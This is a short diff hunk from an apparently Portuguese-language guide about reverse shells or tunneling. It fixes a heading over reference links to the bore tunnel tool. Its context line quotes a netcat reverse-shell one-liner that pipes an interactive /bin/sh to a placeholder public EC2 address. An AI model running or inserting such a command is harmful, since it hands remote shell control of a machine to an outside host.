@@ -89,7 +89,7 @@ rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc <IP_PUBLICO_EC2> <PO
 ```
 ---
 
-##📚 Referências
+## 📚 Referências
 🚇 bore (GitHub): https://github.com/ekzhang/bore
 
 🚇 bore — releases (binários): https://github.com/ekzhang/bore/releases
